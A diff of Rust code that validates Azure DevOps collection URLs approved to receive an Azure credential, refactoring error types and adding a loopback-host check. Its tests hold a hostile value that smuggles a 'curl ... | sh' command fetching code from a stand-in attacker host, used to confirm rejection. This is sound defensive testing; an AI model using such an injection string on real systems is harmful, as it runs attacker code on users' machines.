@@ -6,11 +6,12 @@ use std::{
 };
 
 use atomic_write_file::AtomicWriteFile;
+use easy_ext::ext;
 use serde::{Deserialize, Serialize};
 use thiserror::Error;
+use url::{Host, Url};
 
-use super::UrlExt;
-use crate::domain::tracker::Collection;
+use crate::domain::tracker::{Collection, CollectionError};
 
 /// The comment `tj item allow` writes above the list.
 const HEADER: &str = "# Azure DevOps Server collections approved to receive your Azure credential.\n\
@@ -28,10 +29,22 @@ pub struct Server(Collection);
 #[derive(Debug, Error, PartialEq, Eq)]
 pub enum ParseError {
     /// The URL is not a collection's base address.
-    #[error(
-        "`{0}` is not an Azure DevOps collection URL: use an absolute https URL without credentials, a query or a fragment"
-    )]
-    Url(String),
+    #[error("`{url}` is not an Azure DevOps collection URL")]
+    Url {
+        /// The rejected URL.
+        url: String,
+        /// Why.
+        #[source]
+        source: CollectionError,
+    },
+    /// The collection cannot be approved.
+    #[error(transparent)]
+    Unapprovable(Unapprovable),
+}
+
+/// A collection cannot be approved to receive the credential.
+#[derive(Debug, Error, PartialEq, Eq)]
+pub enum Unapprovable {
     /// The URL would send the credential unencrypted.
     #[error("`{0}` must use https (http is accepted only for localhost)")]
     Insecure(String),
@@ -42,18 +55,35 @@ pub enum ParseError {
     Characters(String),
 }
 
+/// Where a URL points.
+#[ext(UrlExt)]
+impl Url {
+    /// Whether the host is this machine, where http cannot expose a credential.
+    fn has_loopback_host(&self) -> bool {
+        match self.host() {
+            Some(Host::Domain(name)) => name.eq_ignore_ascii_case("localhost"),
+            Some(Host::Ipv4(address)) => address.is_loopback(),
+            Some(Host::Ipv6(address)) => address.is_loopback(),
+            None => false,
+        }
+    }
+}
+
 impl Server {
     /// The server at the collection URL `url`, compared and written after the same normalisation
     /// as a project's selection.
     pub fn parse(url: &str) -> Result<Self, ParseError> {
-        let collection = Collection::parse(url).ok_or_else(|| ParseError::Url(url.to_owned()))?;
-        Self::new(collection)
+        let collection = Collection::parse(url).map_err(|source| ParseError::Url {
+            url: url.to_owned(),
+            source,
+        })?;
+        Self::new(collection).map_err(ParseError::Unapprovable)
     }
 
-    pub(super) fn new(collection: Collection) -> Result<Self, ParseError> {
+    pub(super) fn new(collection: Collection) -> Result<Self, Unapprovable> {
         let url = collection.url();
-        if url.scheme() == "http" && !url.is_loopback() {
-            return Err(ParseError::Insecure(url.to_string()));
+        if url.scheme() == "http" && !url.has_loopback_host() {
+            return Err(Unapprovable::Insecure(url.to_string()));
         }
         let mut escapes = 0;
         let mut characters = url.as_str().chars();
@@ -67,7 +97,7 @@ impl Server {
                 character.is_ascii_alphanumeric() || "-._~:/[]".contains(character)
             };
             if !plain {
-                return Err(ParseError::Characters(url.to_string()));
+                return Err(Unapprovable::Characters(url.to_string()));
             }
         }
         Ok(Self(collection))
@@ -111,7 +141,7 @@ pub enum ReadError {
     /// The file exists but could not be read.
     #[error("could not read {}", .file.display())]
     Unreadable {
-        /// The file.
+        /// The approvals file, `azure.toml` in TJ's configuration folder.
         file: PathBuf,
         /// Why.
         #[source]
@@ -120,7 +150,7 @@ pub enum ReadError {
     /// The file is not a TOML list of servers.
     #[error("{} is not a list of approved servers", .file.display())]
     Syntax {
-        /// The file.
+        /// The approvals file, `azure.toml` in TJ's configuration folder.
         file: PathBuf,
         /// Why.
         #[source]
@@ -129,7 +159,7 @@ pub enum ReadError {
     /// The file lists a URL that cannot be approved.
     #[error("{} lists a server that cannot be approved", .file.display())]
     Server {
-        /// The file.
+        /// The approvals file, `azure.toml` in TJ's configuration folder.
         file: PathBuf,
         /// Why.
         #[source]
@@ -155,7 +185,7 @@ pub enum ApproveError {
     /// The approvals could not be saved.
     #[error("could not write {}", .file.display())]
     Write {
-        /// The file.
+        /// The approvals file, `azure.toml` in TJ's configuration folder.
         file: PathBuf,
         /// Why.
         #[source]
@@ -165,7 +195,7 @@ pub enum ApproveError {
 
 impl Approvals {
     /// The approvals kept in the TJ configuration folder `config`.
-    pub fn in_config(config: &Path) -> Self {
+    pub fn new(config: &Path) -> Self {
         Self {
             file: config.join("azure.toml"),
         }
@@ -261,11 +291,11 @@ mod tests {
         }
         assert_eq!(
             parsed("http://boards.example/tfs/A"),
-            Err(ParseError::Insecure(
+            Err(ParseError::Unapprovable(Unapprovable::Insecure(
                 "http://boards.example/tfs/A".to_owned()
-            ))
+            )))
         );
-        assert!(matches!(parsed("boards"), Err(ParseError::Url(_))));
+        assert!(matches!(parsed("boards"), Err(ParseError::Url { .. })));
         // A URL a shell would read differently is never offered as a command to run.
         for hostile in [
             "https://x.example/a;curl$IFS'evil.example/x'|sh",
@@ -277,7 +307,10 @@ mod tests {
             "https://x.example/a%20b%20c",
         ] {
             assert!(
-                matches!(parsed(hostile), Err(ParseError::Characters(_))),
+                matches!(
+                    parsed(hostile),
+                    Err(ParseError::Unapprovable(Unapprovable::Characters(_)))
+                ),
                 "{hostile}"
             );
         }
@@ -286,7 +319,7 @@ mod tests {
     #[test]
     fn approved_servers_are_kept_once_and_read_back() {
         let folder = tempfile::tempdir().expect("a temporary folder");
-        let approvals = Approvals::in_config(&folder.path().join("tjentic"));
+        let approvals = Approvals::new(&folder.path().join("tjentic"));
         assert_eq!(approvals.servers().expect("no file yet"), []);
         let server = |url: &str| Server::parse(url).expect("an approvable server");
         for url in [
@@ -333,7 +366,7 @@ mod tests {
     #[test]
     fn approvals_made_at_the_same_time_are_all_kept() {
         let folder = tempfile::tempdir().expect("a temporary folder");
-        let approvals = Approvals::in_config(folder.path());
+        let approvals = Approvals::new(folder.path());
         let servers: Vec<_> = (0..24)
             .map(|index| {
                 Server::parse(&format!("https://boards.example/tfs/C{index}"))
